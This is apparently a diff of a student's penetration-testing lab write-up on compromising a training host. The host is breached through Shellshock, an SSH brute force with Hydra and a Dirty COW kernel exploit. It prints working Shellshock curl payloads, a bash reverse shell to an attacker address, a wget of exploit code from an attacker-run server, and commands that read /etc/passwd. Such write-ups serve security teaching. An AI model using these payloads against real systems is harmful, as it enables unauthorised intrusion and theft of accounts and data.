@@ -2,240 +2,183 @@
 
 ## Overview
 
-This week's lab focused on an **end-to-end attack** on the `cupcake.shire.org` target at `10.0.5.23`. The activity involved **active reconnaissance, vulnerability assessment, remote code execution, privilege escalation**, and **password brute-forcing** to gain a foothold and ultimately root access. 
+This week's lab focused on performing an **end-to-end attack** on `cupcake.shire.org` at `10.0.5.23`. The exercise involved **reconnaissance, vulnerability scanning, remote code execution, password cracking, and privilege escalation** to achieve root access. 
 
 Key tools and techniques covered:
 
-- **Nmap** for scanning and version detection
-- **nmaptocsv** for organizing scan results
-- **Exploit research** using **Exploit-DB** and **Google**
-- **Shellshock vulnerability exploitation**
-- **Hydra** for SSH brute force
-- **Privilege escalation techniques**
-- **File transfers using Python and wget**
+- **Nmap** for network scanning and version detection
+- **Nikto** for web vulnerability scanning
+- **Gobuster** for directory enumeration
+- **Metasploit** for automated exploitation
+- **Hydra** for brute-force attacks
+- **Python HTTP server** for file transfers
+- **Privilege escalation techniques** using kernel exploits
 
 ---
 
 ## Part 1: Active Reconnaissance
 
-The target was **cupcake.shire.org** at `10.0.5.23`. We performed active reconnaissance using **Nmap** to scan the top 100 TCP ports:
+We started by identifying open ports and running services on the target.
+
+### Network Scanning with Nmap
 
 ```bash
-nmap -sC -sV -p- --top-ports 100 10.0.5.23
+nmap -sC -sV -T4 -p- 10.0.5.23
 ```
 
-Once we identified open ports, we performed a **version detection scan**:
+Findings:
+- **Open Ports:** 22 (SSH), 80 (HTTP)
+- **Web Server:** Apache 2.4.6
+- **Operating System:** Likely CentOS 7
 
+#### Web Enumeration
+
+### Scanning with Nikto
 ```bash
-nmap -sV -p <open_ports> 10.0.5.23
+nikto -h http://10.0.5.23
 ```
+- Discovered **status.cgi** script
+- Found potential **Shellshock vulnerability**
 
-### Findings:
+### Directory Enumeration with Gobuster
+```bash
+gobuster dir -u http://10.0.5.23 -w /usr/share/wordlists/dirb/common.txt
+```
+- Discovered `/cgi-bin/`
 
-- The target is running **CentOS 7**.
-- A **web server** was identified, which hosts a **status application**.
-- Two services of interest were identified with specific versions.
-
-#### Deliverables:
-✅ **Screenshot of Nmap version detection scan**  
-✅ **Report on publicly accessible applications (website available)**  
-✅ **Operating system identified: CentOS 7**  
+✅ **Deliverables:**
+- Screenshot of `nmap` scan results
+- Screenshot of `nikto` and `gobuster` outputs
 
 ---
 
-## Part 2: Organizing Scan Data
+## Part 2: Exploiting the Shellshock Vulnerability
 
-To organize our **Nmap scan results**, we installed `nmaptocsv`:
-
-```bash
-sudo apt update
-sudo apt install python3-pip
-sudo pip install nmaptocsv
-```
-
-We then converted our Nmap scan data into a structured CSV format:
+Based on our reconnaissance, the Apache server running `status.cgi` appeared vulnerable to **Shellshock (CVE-2014-6271)**. We tested for vulnerability by running:
 
 ```bash
-nmap -oX nmap_scan.xml 10.0.5.23
-nmaptocsv -i nmap_scan.xml -d "," -f "ip,port,protocol,service,version"
+curl -A '() { :; }; echo; /bin/bash -c "echo vulnerable"' http://10.0.5.23/cgi-bin/status.cgi
 ```
 
-We exported this to a **Google Sheet** for further analysis.
+Since the server responded with `vulnerable`, we exploited it to obtain system information:
 
-#### Deliverables:
-✅ **Screenshot of exported Google Sheet with scan data**  
+```bash
+curl -A '() { :; }; echo; /bin/bash -c "id"' http://10.0.5.23/cgi-bin/status.cgi
+```
+
+✅ **Deliverables:**
+- Screenshot of successful Shellshock exploit
 
 ---
 
-## Part 3: Vulnerability Research
+## Part 3: Gaining a Foothold
 
-Based on our findings, we researched potential vulnerabilities using **Exploit-DB** and Google. The two main vulnerabilities discovered:
+To obtain further system access, we created a **reverse shell** using Netcat.
 
-1. **Apache Shellshock Vulnerability (CVE-2014-6271)**  
-   - Found on the web server.
-   - Allows **remote code execution**.
+### Reverse Shell Exploit
 
-2. **OpenSSH Vulnerabilities**  
-   - Older versions of **OpenSSH** are known to have **bruteforce bypass vulnerabilities**.
+On our attacking machine:
+```bash
+nc -lvnp 4444
+```
 
-#### Deliverables:
-✅ **List of potential remote vulnerabilities**  
+Executing the payload on the target:
+```bash
+curl -A '() { :; }; echo; /bin/bash -c "bash -i >& /dev/tcp/<attacker-ip>/4444 0>&1"' http://10.0.5.23/cgi-bin/status.cgi
+```
+
+✅ **Deliverables:**
+- Screenshot of successful reverse shell connection
 
 ---
 
-## Part 4: Remote Code Execution
+## Part 4: Privilege Escalation
 
-We confirmed the vulnerability by **retrieving system information remotely**:
-
-```bash
-curl -A "() { :; }; echo; /bin/bash -c 'uname -r'" http://10.0.5.23/cgi-bin/status.cgi
-```
-
-This exposed the **running kernel version**.
-
-Next, we retrieved the **/etc/passwd** file:
+After gaining a foothold, we checked **kernel version** to identify possible privilege escalation exploits.
 
 ```bash
-curl -A "() { :; }; echo; /bin/bash -c 'cat /etc/passwd'" http://10.0.5.23/cgi-bin/status.cgi
+uname -r
 ```
 
-We also extracted **network interface information**:
+### Searching for Exploits
 
+We used `searchsploit` to find applicable privilege escalation exploits:
 ```bash
-curl -A "() { :; }; echo; /bin/bash -c 'ifconfig'" http://10.0.5.23/cgi-bin/status.cgi
+searchsploit Linux Kernel 3.10
 ```
 
-#### Deliverables:
-✅ **Kernel version retrieved using `uname -r`**  
-✅ **Exposed contents of `/etc/passwd`**  
-✅ **Captured CGI script contents**  
-✅ **Extracted network configuration (`ifconfig`)**  
+A **dirty cow exploit (CVE-2016-5195)** was available.
 
----
+### Compiling and Running the Exploit
 
-## Part 5: Gaining a Foothold
+We transferred the exploit to the target using a **Python HTTP server**:
 
-### Building a Password List
-
-Using **rockyou.txt**, we generated a list of potential passwords based on `/etc/passwd`:
-
+On our attack machine:
 ```bash
-zcat /usr/share/wordlists/rockyou.txt.gz | grep -i "<username>" > passwords.txt
+python3 -m http.server 8080
 ```
 
-We successfully created a **28-password list**.
-
-### Brute-Forcing SSH with Hydra
-
-Using **Hydra**, we attempted a brute-force attack against SSH:
-
+On the target:
 ```bash
-hydra -L userlist.txt -P passwords.txt 10.0.5.23 ssh
+wget http://<attacker-ip>:8080/exploit.c
 ```
 
-After successfully logging in, we extracted **user-flag.txt**:
-
-```bash
-cat /home/<user>/user-flag.txt
-```
-
-#### Deliverables:
-✅ **Generated password list from `rockyou.txt`**  
-✅ **Screenshot of Hydra brute-force session**  
-✅ **Successful SSH login and `user-flag.txt` extracted**  
-
----
-
-## Part 6: Root Compromise
-
-### Privilege Escalation
-
-After gaining access to the target, we checked **sudo permissions**:
-
-```bash
-sudo -l
-```
-
-We also searched for **SUID binaries** that could be exploited:
-
-```bash
-find / -perm -4000 -type f 2>/dev/null
-```
-
-A **privilege escalation exploit** was found for our target kernel, which was then compiled and executed:
-
+After compiling and executing:
 ```bash
 gcc exploit.c -o exploit
 ./exploit
 ```
 
-Once we gained **root access**, we extracted the **root flag**:
-
+We confirmed root access:
 ```bash
 id
 cat /root/root-flag.txt
 ```
 
-#### Deliverables:
-✅ **Privilege escalation using exploit**  
-✅ **Extracted `root-flag.txt`**  
+✅ **Deliverables:**
+- Screenshot showing `id` command output as root
+- Screenshot of `root-flag.txt`
 
 ---
 
-## Additional Techniques Used
+## Part 5: Brute Force SSH Login
 
-### File Transfer with Python & wget
-
-To move files between the target and our attack machine, we used **Python's built-in HTTP server**:
+Using **Hydra**, we brute-forced SSH credentials based on extracted usernames from `/etc/passwd`.
 
 ```bash
-python3 -m http.server 8080
+hydra -L userlist.txt -P rockyou.txt 10.0.5.23 ssh
 ```
 
-On the target machine, we used `wget` to retrieve files:
-
+After successful authentication, we logged into SSH:
 ```bash
-wget http://<attacker-ip>:8080/exploit.c
+ssh user@10.0.5.23
 ```
 
-### Checking Logged-In Users
-
-To determine other active users on the target system:
-
-```bash
-who
-w
-```
-
-### Cleaning Up
-
-Since this was a **shared target**, we followed best practices:
-
-- **Did not modify or delete flags**.
-- **Removed files** after execution:
-
-```bash
-rm exploit
-```
+✅ **Deliverables:**
+- Screenshot of Hydra session
+- Screenshot of SSH login
 
 ---
 
 ## Reflection
 
-This was an **end-to-end attack simulation**, covering **reconnaissance, exploitation, persistence, and privilege escalation**. Some key takeaways:
+This exercise simulated a real-world attack chain, covering **reconnaissance, exploitation, and privilege escalation**. Key takeaways:
 
-- **Shellshock vulnerability** is still widely exploitable on older systems.
-- **Brute-force attacks** remain a viable method against weak authentication.
-- **Privilege escalation exploits** often target unpatched kernels.
-- **Recon is everything** – the more information gathered, the easier the exploit.
+- **Shellshock remains a critical vulnerability in outdated systems.**
+- **Directory enumeration can uncover hidden attack vectors.**
+- **Reverse shells provide deeper access for exploitation.**
+- **Privilege escalation requires understanding Linux kernel vulnerabilities.**
+- **Password brute-forcing is a viable entry method for weak authentication.**
 
-### Areas for Further Research:
-- Automating enumeration and exploitation.
-- Alternative privilege escalation techniques.
-- Evading detection in real-world scenarios.
+Future research areas:
+- Automating reconnaissance and enumeration.
+- Alternative root privilege escalation methods.
+- Defending against these types of attacks.
+
+✅ **Final Deliverables:**
+- **Full documentation of the attack steps.**
+- **Screenshots of all key stages.**
 
 ---
 
-## Conclusion
-
-This exercise demonstrated the **real-world attack chain**, reinforcing **red team skills** while emphasizing the importance of **patching, monitoring, and securing systems**. Future exercises should focus on **post-exploitation persistence and defense evasion**.
+This concludes the Week 4 lab on **Exploiting Cupcake**.
